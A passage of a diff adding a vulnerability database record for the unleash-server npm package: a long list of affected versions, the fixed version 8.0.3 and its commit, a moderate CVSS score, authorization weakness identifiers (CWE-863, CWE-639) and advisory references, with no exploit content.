+      - pkg:npm/unleash-server@4.18.0-beta.6
+      - pkg:npm/unleash-server@4.18.0-beta.7
+      - pkg:npm/unleash-server@4.18.0-beta.8
+      - pkg:npm/unleash-server@4.18.0-beta.9
+      - pkg:npm/unleash-server@4.18.0-beta.10
+      - pkg:npm/unleash-server@4.18.0-beta.11
+      - pkg:npm/unleash-server@4.18.0-beta.12
+      - pkg:npm/unleash-server@4.18.0-beta.13
+      - pkg:npm/unleash-server@4.18.0-beta.14
+      - pkg:npm/unleash-server@4.18.0
+      - pkg:npm/unleash-server@4.18.1
+      - pkg:npm/unleash-server@4.18.3
+      - pkg:npm/unleash-server@4.18.4
+      - pkg:npm/unleash-server@4.18.5
+      - pkg:npm/unleash-server@4.18.6
+      - pkg:npm/unleash-server@4.18.7
+      - pkg:npm/unleash-server@4.18.8
+      - pkg:npm/unleash-server@4.18.9
+      - pkg:npm/unleash-server@4.19.0-beta.0
+      - pkg:npm/unleash-server@4.19.0-beta.1
+      - pkg:npm/unleash-server@4.19.0-beta.2
+      - pkg:npm/unleash-server@4.19.0
+      - pkg:npm/unleash-server@4.19.1
+      - pkg:npm/unleash-server@4.19.2
+      - pkg:npm/unleash-server@4.19.3
+      - pkg:npm/unleash-server@4.19.4
+      - pkg:npm/unleash-server@4.19.5
+      - pkg:npm/unleash-server@4.20.0-beta.0
+      - pkg:npm/unleash-server@4.20.0-beta.1
+      - pkg:npm/unleash-server@4.20.0-beta.2
+      - pkg:npm/unleash-server@4.20.0-beta.3
+      - pkg:npm/unleash-server@4.20.0-beta.4
+      - pkg:npm/unleash-server@4.20.0-beta.5
+      - pkg:npm/unleash-server@4.20.0-beta.6
+      - pkg:npm/unleash-server@4.20.0
+      - pkg:npm/unleash-server@4.20.1-beta.0
+      - pkg:npm/unleash-server@4.20.1-beta.1
+      - pkg:npm/unleash-server@4.20.1
+      - pkg:npm/unleash-server@4.20.2-beta.0
+      - pkg:npm/unleash-server@4.20.2
+      - pkg:npm/unleash-server@4.20.3
+      - pkg:npm/unleash-server@4.20.4
+      - pkg:npm/unleash-server@4.20.5-beta.0
+      - pkg:npm/unleash-server@4.20.5
+      - pkg:npm/unleash-server@4.20.6
+      - pkg:npm/unleash-server@4.21.0-beta.0
+      - pkg:npm/unleash-server@4.21.0-beta.1
+      - pkg:npm/unleash-server@4.21.0-beta.2
+      - pkg:npm/unleash-server@4.21.0-beta.3
+      - pkg:npm/unleash-server@4.21.0-beta.4
+      - pkg:npm/unleash-server@4.21.0-beta.5
+      - pkg:npm/unleash-server@4.21.0-beta.6
+      - pkg:npm/unleash-server@4.21.0-beta.7
+      - pkg:npm/unleash-server@4.21.0-beta.8
+      - pkg:npm/unleash-server@4.21.0-beta.13
+      - pkg:npm/unleash-server@4.21.0-beta.14
+      - pkg:npm/unleash-server@4.21.0-beta.15
+      - pkg:npm/unleash-server@4.21.0-beta.16
+      - pkg:npm/unleash-server@4.21.0-beta.17
+      - pkg:npm/unleash-server@4.21.0-beta.18
+      - pkg:npm/unleash-server@4.21.0-beta.19
+      - pkg:npm/unleash-server@4.21.0-beta.20
+      - pkg:npm/unleash-server@4.21.0-beta.21
+      - pkg:npm/unleash-server@4.21.0-beta.22
+      - pkg:npm/unleash-server@4.21.0-beta.23
+      - pkg:npm/unleash-server@4.21.0-beta.24
+      - pkg:npm/unleash-server@4.21.0-beta.25
+      - pkg:npm/unleash-server@4.21.0-beta.26
+      - pkg:npm/unleash-server@4.21.0-beta.27
+      - pkg:npm/unleash-server@4.21.0-beta.28
+      - pkg:npm/unleash-server@4.21.0-beta.29
+      - pkg:npm/unleash-server@4.21.0-beta.30
+      - pkg:npm/unleash-server@4.21.0-beta.31
+      - pkg:npm/unleash-server@4.21.0-beta.32
+      - pkg:npm/unleash-server@4.21.0-beta.33
+      - pkg:npm/unleash-server@4.21.0-beta.34
+      - pkg:npm/unleash-server@4.21.0-beta.35
+      - pkg:npm/unleash-server@4.21.0-beta.36
+      - pkg:npm/unleash-server@4.21.0-beta.37
+      - pkg:npm/unleash-server@4.21.0-beta.38
+      - pkg:npm/unleash-server@4.21.0-beta.39
+      - pkg:npm/unleash-server@4.21.0-beta.40
+      - pkg:npm/unleash-server@4.21.0-beta.41
+      - pkg:npm/unleash-server@4.21.0-beta.42
+      - pkg:npm/unleash-server@4.21.0-beta.43
+      - pkg:npm/unleash-server@4.21.0-beta.44
+      - pkg:npm/unleash-server@4.21.0-beta.45
+      - pkg:npm/unleash-server@4.21.0-beta.46
+      - pkg:npm/unleash-server@4.21.0-beta.47
+      - pkg:npm/unleash-server@4.21.0-beta.48
+      - pkg:npm/unleash-server@4.21.0-beta.49
+      - pkg:npm/unleash-server@4.21.0-beta.50
+      - pkg:npm/unleash-server@4.21.0-beta.51
+      - pkg:npm/unleash-server@4.21.0-beta.52
+      - pkg:npm/unleash-server@4.21.0-beta.53
+      - pkg:npm/unleash-server@4.21.0-beta.54
+      - pkg:npm/unleash-server@4.21.0-beta.55
+      - pkg:npm/unleash-server@4.21.0-beta.56
+      - pkg:npm/unleash-server@4.21.0-beta.57
+      - pkg:npm/unleash-server@4.21.0
+      - pkg:npm/unleash-server@4.21.1-beta.0
+      - pkg:npm/unleash-server@4.21.1
+      - pkg:npm/unleash-server@4.21.2
+      - pkg:npm/unleash-server@4.21.3
+      - pkg:npm/unleash-server@4.22.0-beta.1
+      - pkg:npm/unleash-server@4.22.0-beta.2
+      - pkg:npm/unleash-server@4.22.0-beta.3
+      - pkg:npm/unleash-server@4.22.0-beta.4
+      - pkg:npm/unleash-server@4.22.0-beta.5
+      - pkg:npm/unleash-server@4.22.0-beta.6
+      - pkg:npm/unleash-server@4.22.0-beta.7
+      - pkg:npm/unleash-server@4.22.0-beta.8
+      - pkg:npm/unleash-server@4.22.0-beta.9
+      - pkg:npm/unleash-server@4.22.0-beta.10
+      - pkg:npm/unleash-server@4.22.0-beta.11
+      - pkg:npm/unleash-server@4.22.0-beta.12
+      - pkg:npm/unleash-server@4.22.0-beta.13
+      - pkg:npm/unleash-server@4.22.0-beta.14
+      - pkg:npm/unleash-server@4.22.0-beta.15
+      - pkg:npm/unleash-server@4.22.0-beta.16
+      - pkg:npm/unleash-server@4.22.0-beta.17
+      - pkg:npm/unleash-server@4.22.0-beta.18
+      - pkg:npm/unleash-server@4.22.0-beta.19
+      - pkg:npm/unleash-server@4.22.0-beta.20
+      - pkg:npm/unleash-server@4.22.0-beta.21
+      - pkg:npm/unleash-server@4.22.0-beta.22
+      - pkg:npm/unleash-server@4.22.0-beta.23
+      - pkg:npm/unleash-server@4.22.0-beta.24
+      - pkg:npm/unleash-server@4.22.0-beta.25
+      - pkg:npm/unleash-server@4.22.0-beta.26
+      - pkg:npm/unleash-server@4.22.0-beta.27
+      - pkg:npm/unleash-server@4.22.0-beta.28
+      - pkg:npm/unleash-server@4.22.0-beta.29
+      - pkg:npm/unleash-server@4.22.0-beta.30
+      - pkg:npm/unleash-server@4.22.0-beta.31
+      - pkg:npm/unleash-server@4.22.0-beta.32
+      - pkg:npm/unleash-server@4.22.0-beta.33
+      - pkg:npm/unleash-server@4.22.0-beta.34
+      - pkg:npm/unleash-server@4.22.0-beta.35
+      - pkg:npm/unleash-server@4.22.0-beta.36
+      - pkg:npm/unleash-server@4.22.0-beta.37
+      - pkg:npm/unleash-server@4.22.0-beta.38
+      - pkg:npm/unleash-server@4.22.0-beta.39
+      - pkg:npm/unleash-server@4.22.0-beta.40
+      - pkg:npm/unleash-server@4.22.0-beta.41
+      - pkg:npm/unleash-server@4.22.0-beta.42
+      - pkg:npm/unleash-server@4.22.0-beta.43
+      - pkg:npm/unleash-server@4.22.0-beta.44
+      - pkg:npm/unleash-server@4.22.0-beta.45
+      - pkg:npm/unleash-server@4.22.0-beta.46
+      - pkg:npm/unleash-server@4.22.0-beta.47
+      - pkg:npm/unleash-server@4.22.0-beta.48
+      - pkg:npm/unleash-server@4.22.0-beta.49
+      - pkg:npm/unleash-server@4.22.0-beta.50
+      - pkg:npm/unleash-server@4.22.0-beta.51
+      - pkg:npm/unleash-server@4.22.0-beta.52
+      - pkg:npm/unleash-server@4.22.0-beta.53
+      - pkg:npm/unleash-server@4.22.0-beta.54
+      - pkg:npm/unleash-server@4.22.0-beta.55
+      - pkg:npm/unleash-server@4.22.0-beta.56
+      - pkg:npm/unleash-server@4.22.0-beta.57
+      - pkg:npm/unleash-server@4.22.0-beta.58
+      - pkg:npm/unleash-server@4.22.0-beta.59
+      - pkg:npm/unleash-server@4.22.0-beta.60
+      - pkg:npm/unleash-server@4.22.0-beta.61
+      - pkg:npm/unleash-server@4.22.0-beta.62
+      - pkg:npm/unleash-server@4.22.0-beta.63
+      - pkg:npm/unleash-server@4.22.0-beta.64
+      - pkg:npm/unleash-server@4.22.0-beta.65
+      - pkg:npm/unleash-server@4.22.0-beta.66
+      - pkg:npm/unleash-server@4.22.0-beta.67
+      - pkg:npm/unleash-server@4.22.0-beta.68
+      - pkg:npm/unleash-server@4.22.0-beta.69
+      - pkg:npm/unleash-server@4.22.0-beta.70
+      - pkg:npm/unleash-server@4.22.0-beta.71
+      - pkg:npm/unleash-server@4.22.0-beta.72
+      - pkg:npm/unleash-server@4.22.0-beta.73
+      - pkg:npm/unleash-server@4.22.0-beta.74
+      - pkg:npm/unleash-server@4.22.0-beta.75
+      - pkg:npm/unleash-server@4.22.0-beta.76
+      - pkg:npm/unleash-server@4.22.0-beta.77
+      - pkg:npm/unleash-server@4.22.0-beta.78
+      - pkg:npm/unleash-server@4.22.0-beta.79
+      - pkg:npm/unleash-server@4.22.0-beta.80
+      - pkg:npm/unleash-server@4.22.0-beta.81
+      - pkg:npm/unleash-server@4.22.0-beta.82
+      - pkg:npm/unleash-server@4.22.0-beta.83
+      - pkg:npm/unleash-server@4.22.0-beta.84
+      - pkg:npm/unleash-server@4.22.0-beta.85
+      - pkg:npm/unleash-server@4.22.0-beta.86
+      - pkg:npm/unleash-server@4.22.0-beta.87
+      - pkg:npm/unleash-server@4.22.0-beta.88
+      - pkg:npm/unleash-server@4.22.0-beta.89
+      - pkg:npm/unleash-server@4.22.0-beta.90
+      - pkg:npm/unleash-server@4.22.0-beta.91
+      - pkg:npm/unleash-server@4.22.0-beta.92
+      - pkg:npm/unleash-server@4.22.0-beta.93
+      - pkg:npm/unleash-server@4.22.0-beta.94
+      - pkg:npm/unleash-server@4.22.0-beta.95
+      - pkg:npm/unleash-server@4.22.0-beta.96
+      - pkg:npm/unleash-server@4.22.0-beta.97
+      - pkg:npm/unleash-server@4.22.0-beta.98
+      - pkg:npm/unleash-server@4.22.0-beta.99
+      - pkg:npm/unleash-server@4.22.0-beta.100
+      - pkg:npm/unleash-server@4.22.0-beta.101
+      - pkg:npm/unleash-server@4.22.0-beta.102
+      - pkg:npm/unleash-server@4.22.0-beta.103
+      - pkg:npm/unleash-server@4.22.0-beta.104
+      - pkg:npm/unleash-server@4.22.0-beta.105
+      - pkg:npm/unleash-server@4.22.0-beta.106
+      - pkg:npm/unleash-server@4.22.0-beta.107
+      - pkg:npm/unleash-server@4.22.0-beta.108
+      - pkg:npm/unleash-server@4.22.0-beta.109
+      - pkg:npm/unleash-server@4.22.0-beta.110
+      - pkg:npm/unleash-server@4.22.0-beta.111
+      - pkg:npm/unleash-server@4.22.0-beta.112
+      - pkg:npm/unleash-server@4.22.0-beta.113
+      - pkg:npm/unleash-server@4.22.0-beta.114
+      - pkg:npm/unleash-server@4.22.0-beta.115
+      - pkg:npm/unleash-server@4.22.0-beta.116
+      - pkg:npm/unleash-server@4.22.0-beta.117
+      - pkg:npm/unleash-server@4.22.0-beta.118
+      - pkg:npm/unleash-server@4.22.0-beta.119
+      - pkg:npm/unleash-server@4.22.0-beta.120
+      - pkg:npm/unleash-server@4.22.0-beta.121
+      - pkg:npm/unleash-server@4.22.0-beta.122
+      - pkg:npm/unleash-server@4.22.0-beta.123
+      - pkg:npm/unleash-server@4.22.0-beta.124
+      - pkg:npm/unleash-server@4.22.0-beta.125
+      - pkg:npm/unleash-server@4.22.0-beta.126
+      - pkg:npm/unleash-server@4.22.0-beta.127
+      - pkg:npm/unleash-server@4.22.0-beta.128
+      - pkg:npm/unleash-server@4.22.0-beta.129
+      - pkg:npm/unleash-server@4.22.0-beta.130
+      - pkg:npm/unleash-server@4.22.0-beta.131
+      - pkg:npm/unleash-server@4.22.0-beta.132
+      - pkg:npm/unleash-server@4.22.0-beta.133
+      - pkg:npm/unleash-server@4.22.0-beta.134
+      - pkg:npm/unleash-server@4.22.0-beta.135
+      - pkg:npm/unleash-server@4.22.0-beta.136
+      - pkg:npm/unleash-server@4.22.0-beta.137
+      - pkg:npm/unleash-server@4.22.0-beta.138
+      - pkg:npm/unleash-server@4.22.0-beta.139
+      - pkg:npm/unleash-server@4.22.0-beta.140
+      - pkg:npm/unleash-server@4.22.0-beta.141
+      - pkg:npm/unleash-server@4.22.0
+      - pkg:npm/unleash-server@4.22.1
+      - pkg:npm/unleash-server@4.22.2
+      - pkg:npm/unleash-server@4.22.3
+      - pkg:npm/unleash-server@4.22.5
+      - pkg:npm/unleash-server@4.22.6
+      - pkg:npm/unleash-server@4.22.7
+      - pkg:npm/unleash-server@4.22.8
+      - pkg:npm/unleash-server@4.22.9
+      - pkg:npm/unleash-server@4.23.0-beta.0
+      - pkg:npm/unleash-server@4.23.0-beta.1
+      - pkg:npm/unleash-server@4.23.0-beta.2
+      - pkg:npm/unleash-server@4.23.0-beta.3
+      - pkg:npm/unleash-server@4.23.0-beta.4
+      - pkg:npm/unleash-server@4.23.0-beta.5
+      - pkg:npm/unleash-server@4.23.0-beta.6
+      - pkg:npm/unleash-server@4.23.0-beta.7
+      - pkg:npm/unleash-server@4.23.0-beta.8
+      - pkg:npm/unleash-server@4.23.0-beta.9
+      - pkg:npm/unleash-server@4.23.0-beta.10
+      - pkg:npm/unleash-server@4.23.0-beta.11
+      - pkg:npm/unleash-server@4.23.0-beta.12
+      - pkg:npm/unleash-server@4.23.0-beta.13
+      - pkg:npm/unleash-server@4.23.0-beta.14
+      - pkg:npm/unleash-server@4.23.0-beta.15
+      - pkg:npm/unleash-server@4.23.0-beta.16
+      - pkg:npm/unleash-server@4.23.0-beta.17
+      - pkg:npm/unleash-server@4.23.0-beta.18
+      - pkg:npm/unleash-server@4.23.0-beta.19
+      - pkg:npm/unleash-server@4.23.0-beta.20
+      - pkg:npm/unleash-server@4.23.0-beta.21
+      - pkg:npm/unleash-server@4.23.0-beta.22
+      - pkg:npm/unleash-server@4.23.0-beta.23
+      - pkg:npm/unleash-server@4.23.0-beta.24
+      - pkg:npm/unleash-server@4.23.0-beta.25
+      - pkg:npm/unleash-server@4.23.0-beta.26
+      - pkg:npm/unleash-server@4.23.0-beta.27
+      - pkg:npm/unleash-server@4.23.0-beta.28
+      - pkg:npm/unleash-server@4.23.0-beta.29
+      - pkg:npm/unleash-server@4.23.0-beta.30
+      - pkg:npm/unleash-server@4.23.0-beta.31
+      - pkg:npm/unleash-server@4.23.0-beta.32
+      - pkg:npm/unleash-server@4.23.0-beta.33
+      - pkg:npm/unleash-server@4.23.0-beta.34
+      - pkg:npm/unleash-server@4.23.0-beta.35
+      - pkg:npm/unleash-server@4.23.0-beta.36
+      - pkg:npm/unleash-server@4.23.0-beta.37
+      - pkg:npm/unleash-server@4.23.0-beta.38
+      - pkg:npm/unleash-server@4.23.0-beta.39
+      - pkg:npm/unleash-server@4.23.0-beta.40
+      - pkg:npm/unleash-server@4.23.0-beta.41
+      - pkg:npm/unleash-server@4.23.0-beta.42
+      - pkg:npm/unleash-server@4.23.0-beta.43
+      - pkg:npm/unleash-server@4.23.0-beta.44
+      - pkg:npm/unleash-server@4.23.0-beta.45
+      - pkg:npm/unleash-server@4.23.0-beta.46
+      - pkg:npm/unleash-server@4.23.0-beta.47
+      - pkg:npm/unleash-server@4.23.0-beta.48
+      - pkg:npm/unleash-server@4.23.0-beta.49
+      - pkg:npm/unleash-server@4.23.0-beta.50
+      - pkg:npm/unleash-server@4.23.0-beta.51
+      - pkg:npm/unleash-server@4.23.0-beta.52
+      - pkg:npm/unleash-server@4.23.0-beta.53
+      - pkg:npm/unleash-server@4.23.0-beta.54
+      - pkg:npm/unleash-server@4.23.0-beta.55
+      - pkg:npm/unleash-server@4.23.0-beta.56
+      - pkg:npm/unleash-server@4.23.0-beta.57
+      - pkg:npm/unleash-server@4.23.0-beta.58
+      - pkg:npm/unleash-server@4.23.0-beta.59
+      - pkg:npm/unleash-server@4.23.0-beta.60
+      - pkg:npm/unleash-server@4.23.0-beta.61
+      - pkg:npm/unleash-server@4.23.0-beta.62
+      - pkg:npm/unleash-server@4.23.0-beta.63
+      - pkg:npm/unleash-server@4.23.0-beta.64
+      - pkg:npm/unleash-server@4.23.0-beta.65
+      - pkg:npm/unleash-server@4.23.0-beta.66
+      - pkg:npm/unleash-server@4.23.0-beta.67
+      - pkg:npm/unleash-server@4.23.0-beta.68
+      - pkg:npm/unleash-server@4.23.0-beta.69
+      - pkg:npm/unleash-server@4.23.0-beta.70
+      - pkg:npm/unleash-server@4.23.0-beta.71
+      - pkg:npm/unleash-server@4.23.0-beta.72
+      - pkg:npm/unleash-server@4.23.0-beta.73
+      - pkg:npm/unleash-server@4.23.0-beta.74
+      - pkg:npm/unleash-server@4.23.0-beta.75
+      - pkg:npm/unleash-server@4.23.0-beta.76
+      - pkg:npm/unleash-server@4.23.0-beta.77
+      - pkg:npm/unleash-server@4.23.0-beta.78
+      - pkg:npm/unleash-server@4.23.0-beta.79
+      - pkg:npm/unleash-server@4.23.0-beta.80
+      - pkg:npm/unleash-server@4.23.0-beta.81
+      - pkg:npm/unleash-server@4.23.0-beta.82
+      - pkg:npm/unleash-server@4.23.0-beta.83
+      - pkg:npm/unleash-server@4.23.0-beta.84
+      - pkg:npm/unleash-server@4.23.1
+      - pkg:npm/unleash-server@4.23.2
+      - pkg:npm/unleash-server@4.23.3
+      - pkg:npm/unleash-server@4.23.4
+      - pkg:npm/unleash-server@5.0.0-beta.0
+      - pkg:npm/unleash-server@5.0.0-beta.1
+      - pkg:npm/unleash-server@5.0.0-beta.2
+      - pkg:npm/unleash-server@5.0.0
+      - pkg:npm/unleash-server@5.0.1
+      - pkg:npm/unleash-server@5.0.2
+      - pkg:npm/unleash-server@5.0.4
+      - pkg:npm/unleash-server@5.0.5
+      - pkg:npm/unleash-server@5.0.6
+      - pkg:npm/unleash-server@5.0.7
+      - pkg:npm/unleash-server@5.0.8
+      - pkg:npm/unleash-server@5.0.9
+      - pkg:npm/unleash-server@5.0.10
+      - pkg:npm/unleash-server@5.0.11
+      - pkg:npm/unleash-server@5.1.0-beta.0
+      - pkg:npm/unleash-server@5.1.0-beta.1
+      - pkg:npm/unleash-server@5.1.0-beta.2
+      - pkg:npm/unleash-server@5.1.0-beta.3
+      - pkg:npm/unleash-server@5.1.0-beta.4
+      - pkg:npm/unleash-server@5.1.0-beta.5
+      - pkg:npm/unleash-server@5.1.0-beta.6
+      - pkg:npm/unleash-server@5.1.0-beta.7
+      - pkg:npm/unleash-server@5.1.0-beta.8
+      - pkg:npm/unleash-server@5.1.0-beta.9
+      - pkg:npm/unleash-server@5.1.0-beta.10
+      - pkg:npm/unleash-server@5.1.0-beta.11
+      - pkg:npm/unleash-server@5.1.0-beta.12
+      - pkg:npm/unleash-server@5.1.0-beta.13
+      - pkg:npm/unleash-server@5.1.0-beta.14
+      - pkg:npm/unleash-server@5.1.0-beta.15
+      - pkg:npm/unleash-server@5.1.0-beta.16
+      - pkg:npm/unleash-server@5.1.0-beta.17
+      - pkg:npm/unleash-server@5.1.0-beta.18
+      - pkg:npm/unleash-server@5.1.0-beta.19
+      - pkg:npm/unleash-server@5.1.0-beta.20
+      - pkg:npm/unleash-server@5.1.0-beta.21
+      - pkg:npm/unleash-server@5.1.0-beta.22
+      - pkg:npm/unleash-server@5.1.0-beta.23
+      - pkg:npm/unleash-server@5.1.0-beta.24
+      - pkg:npm/unleash-server@5.1.0-beta.25
+      - pkg:npm/unleash-server@5.1.0-beta.26
+      - pkg:npm/unleash-server@5.1.0-beta.27
+      - pkg:npm/unleash-server@5.1.0-beta.28
+      - pkg:npm/unleash-server@5.1.0-beta.29
+      - pkg:npm/unleash-server@5.1.0-beta.30
+      - pkg:npm/unleash-server@5.1.0-beta.31
+      - pkg:npm/unleash-server@5.1.0-beta.33
+      - pkg:npm/unleash-server@5.1.0-beta.34
+      - pkg:npm/unleash-server@5.1.0-beta.35
+      - pkg:npm/unleash-server@5.1.0-beta.36
+      - pkg:npm/unleash-server@5.1.0-beta.37
+      - pkg:npm/unleash-server@5.1.0-beta.38
+      - pkg:npm/unleash-server@5.1.0-beta.39
+      - pkg:npm/unleash-server@5.1.0-beta.40
+      - pkg:npm/unleash-server@5.1.0-beta.41
+      - pkg:npm/unleash-server@5.1.0-beta.42
+      - pkg:npm/unleash-server@5.1.0-beta.43
+      - pkg:npm/unleash-server@5.1.0-beta.44
+      - pkg:npm/unleash-server@5.1.0-beta.45
+      - pkg:npm/unleash-server@5.1.0-beta.46
+      - pkg:npm/unleash-server@5.1.0-beta.47
+      - pkg:npm/unleash-server@5.1.0-beta.48
+      - pkg:npm/unleash-server@5.1.0-beta.49
+      - pkg:npm/unleash-server@5.1.0-beta.50
+      - pkg:npm/unleash-server@5.1.0-beta.51
+      - pkg:npm/unleash-server@5.1.0-beta.52
+      - pkg:npm/unleash-server@5.1.0-beta.53
+      - pkg:npm/unleash-server@5.1.0-beta.54
+      - pkg:npm/unleash-server@5.1.0-rc.test.0
+      - pkg:npm/unleash-server@5.1.0
+      - pkg:npm/unleash-server@5.1.1
+      - pkg:npm/unleash-server@5.1.2
+      - pkg:npm/unleash-server@5.1.3
+      - pkg:npm/unleash-server@5.1.4
+      - pkg:npm/unleash-server@5.1.5
+      - pkg:npm/unleash-server@5.1.6
+      - pkg:npm/unleash-server@5.1.7
+      - pkg:npm/unleash-server@5.1.8
+      - pkg:npm/unleash-server@5.1.9
+      - pkg:npm/unleash-server@5.2.0
+      - pkg:npm/unleash-server@5.2.2
+      - pkg:npm/unleash-server@5.2.3
+      - pkg:npm/unleash-server@5.2.4
+      - pkg:npm/unleash-server@5.2.5
+      - pkg:npm/unleash-server@5.2.6
+      - pkg:npm/unleash-server@5.2.7
+      - pkg:npm/unleash-server@5.2.8
+      - pkg:npm/unleash-server@5.2.9
+      - pkg:npm/unleash-server@5.3.0
+      - pkg:npm/unleash-server@5.3.1
+      - pkg:npm/unleash-server@5.3.2
+      - pkg:npm/unleash-server@5.3.3
+      - pkg:npm/unleash-server@5.3.4
+      - pkg:npm/unleash-server@5.3.5
+      - pkg:npm/unleash-server@5.4.0
+      - pkg:npm/unleash-server@5.4.1
+      - pkg:npm/unleash-server@5.4.2
+      - pkg:npm/unleash-server@5.4.3
+      - pkg:npm/unleash-server@5.4.4
+      - pkg:npm/unleash-server@5.5.0
+      - pkg:npm/unleash-server@5.5.1
+      - pkg:npm/unleash-server@5.5.2
+      - pkg:npm/unleash-server@5.5.3
+      - pkg:npm/unleash-server@5.5.4
+      - pkg:npm/unleash-server@5.5.5
+      - pkg:npm/unleash-server@5.5.6
+      - pkg:npm/unleash-server@5.5.7
+      - pkg:npm/unleash-server@5.6.0
+      - pkg:npm/unleash-server@5.6.1
+      - pkg:npm/unleash-server@5.6.2
+      - pkg:npm/unleash-server@5.6.3
+      - pkg:npm/unleash-server@5.6.4
+      - pkg:npm/unleash-server@5.6.5
+      - pkg:npm/unleash-server@5.6.6
+      - pkg:npm/unleash-server@5.6.7
+      - pkg:npm/unleash-server@5.6.8
+      - pkg:npm/unleash-server@5.6.9
+      - pkg:npm/unleash-server@5.6.10
+      - pkg:npm/unleash-server@5.7.0
+      - pkg:npm/unleash-server@5.7.1
+      - pkg:npm/unleash-server@5.7.2
+      - pkg:npm/unleash-server@5.7.3
+      - pkg:npm/unleash-server@5.8.0
+      - pkg:npm/unleash-server@5.8.1
+      - pkg:npm/unleash-server@5.8.2
+      - pkg:npm/unleash-server@5.9.0
+      - pkg:npm/unleash-server@5.9.1
+      - pkg:npm/unleash-server@5.9.2
+      - pkg:npm/unleash-server@5.9.3
+      - pkg:npm/unleash-server@5.9.4
+      - pkg:npm/unleash-server@5.9.5
+      - pkg:npm/unleash-server@5.9.6
+      - pkg:npm/unleash-server@5.10.0
+      - pkg:npm/unleash-server@5.10.1
+      - pkg:npm/unleash-server@5.10.2
+      - pkg:npm/unleash-server@5.11.0
+      - pkg:npm/unleash-server@5.11.1
+      - pkg:npm/unleash-server@5.11.2
+      - pkg:npm/unleash-server@5.11.3
+      - pkg:npm/unleash-server@5.12.0
+      - pkg:npm/unleash-server@5.12.1
+      - pkg:npm/unleash-server@5.12.2
+      - pkg:npm/unleash-server@5.12.3
+      - pkg:npm/unleash-server@5.12.4
+      - pkg:npm/unleash-server@5.12.5
+      - pkg:npm/unleash-server@5.12.7
+      - pkg:npm/unleash-server@5.12.8
+      - pkg:npm/unleash-server@6.0.0
+      - pkg:npm/unleash-server@6.0.1
+      - pkg:npm/unleash-server@6.0.2
+      - pkg:npm/unleash-server@6.0.3
+      - pkg:npm/unleash-server@6.0.4
+      - pkg:npm/unleash-server@6.0.5
+      - pkg:npm/unleash-server@6.0.6
+      - pkg:npm/unleash-server@6.0.7
+      - pkg:npm/unleash-server@6.1.0
+      - pkg:npm/unleash-server@6.1.2
+      - pkg:npm/unleash-server@6.1.3
+      - pkg:npm/unleash-server@6.1.4
+      - pkg:npm/unleash-server@6.1.5
+      - pkg:npm/unleash-server@6.1.6
+      - pkg:npm/unleash-server@6.1.7
+      - pkg:npm/unleash-server@6.1.8
+      - pkg:npm/unleash-server@6.1.9
+      - pkg:npm/unleash-server@6.1.10
+      - pkg:npm/unleash-server@6.1.11
+      - pkg:npm/unleash-server@6.1.12
+      - pkg:npm/unleash-server@6.2.0
+      - pkg:npm/unleash-server@6.2.1
+      - pkg:npm/unleash-server@6.2.2
+      - pkg:npm/unleash-server@6.2.3
+      - pkg:npm/unleash-server@6.2.4
+      - pkg:npm/unleash-server@6.3.0
+      - pkg:npm/unleash-server@6.4.0
+      - pkg:npm/unleash-server@6.4.1
+      - pkg:npm/unleash-server@6.5.0
+      - pkg:npm/unleash-server@6.5.1
+      - pkg:npm/unleash-server@6.5.2
+      - pkg:npm/unleash-server@6.5.3
+      - pkg:npm/unleash-server@6.6.0
+      - pkg:npm/unleash-server@6.7.0
+      - pkg:npm/unleash-server@6.7.1
+      - pkg:npm/unleash-server@6.7.2
+      - pkg:npm/unleash-server@6.8.0
+      - pkg:npm/unleash-server@6.9.0
+      - pkg:npm/unleash-server@6.9.1
+      - pkg:npm/unleash-server@6.9.2
+      - pkg:npm/unleash-server@6.10.0
+      - pkg:npm/unleash-server@6.10.1
+      - pkg:npm/unleash-server@7.0.0
+      - pkg:npm/unleash-server@7.0.1
+      - pkg:npm/unleash-server@7.0.2
+      - pkg:npm/unleash-server@7.0.3
+      - pkg:npm/unleash-server@7.0.4
+      - pkg:npm/unleash-server@7.0.5
+      - pkg:npm/unleash-server@7.0.6
+      - pkg:npm/unleash-server@7.1.0
+      - pkg:npm/unleash-server@7.1.1
+      - pkg:npm/unleash-server@7.1.2
+      - pkg:npm/unleash-server@7.2.0
+      - pkg:npm/unleash-server@7.2.1
+      - pkg:npm/unleash-server@7.2.2
+      - pkg:npm/unleash-server@7.2.3
+      - pkg:npm/unleash-server@7.3.0
+      - pkg:npm/unleash-server@7.4.0
+      - pkg:npm/unleash-server@7.4.1
+      - pkg:npm/unleash-server@7.4.2
+      - pkg:npm/unleash-server@7.4.3
+      - pkg:npm/unleash-server@7.5.0
+      - pkg:npm/unleash-server@7.5.1
+      - pkg:npm/unleash-server@7.5.2
+      - pkg:npm/unleash-server@7.6.1
+      - pkg:npm/unleash-server@7.6.2
+      - pkg:npm/unleash-server@7.6.3
+      - pkg:npm/unleash-server@7.6.4
+      - pkg:npm/unleash-server@7.6.5-beta.0
+      - pkg:npm/unleash-server@7.6.5-beta.1
+      - pkg:npm/unleash-server@7.6.5-beta.2
+      - pkg:npm/unleash-server@7.6.5
+      - pkg:npm/unleash-server@8.0.0
+      - pkg:npm/unleash-server@8.0.1
+      - pkg:npm/unleash-server@8.0.2
+    fixed_packages:
+      - pkg:npm/unleash-server@8.0.3
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/unleash/unleash
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/unleash/unleash
+        commit: 43e8db37b846921c8a94db58b44935ecbd15d9d1
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '4.3'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-5ffh-6f9q-5hhr/GHSA-5ffh-6f9q-5hhr.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-863
+  - CWE-639
+references:
+  - url: https://github.com/Unleash/unleash
+    reference_type:
+    reference_id:
+  - url: https://github.com/Unleash/unleash/commit/43e8db37b846921c8a94db58b44935ecbd15d9d1
+    reference_type: other
+    reference_id: 43e8db37b846921c8a94db58b44935ecbd15d9d1
+  - url: https://github.com/Unleash/unleash/security/advisories/GHSA-5ffh-6f9q-5hhr
+    reference_type: other
+    reference_id: GHSA-5ffh-6f9q-5hhr
+  - url: https://github.com/Unleash/unleash/releases/tag/v8.0.3
+    reference_type: other
+    reference_id: v8.0.3
+exploits: []
+status: Published
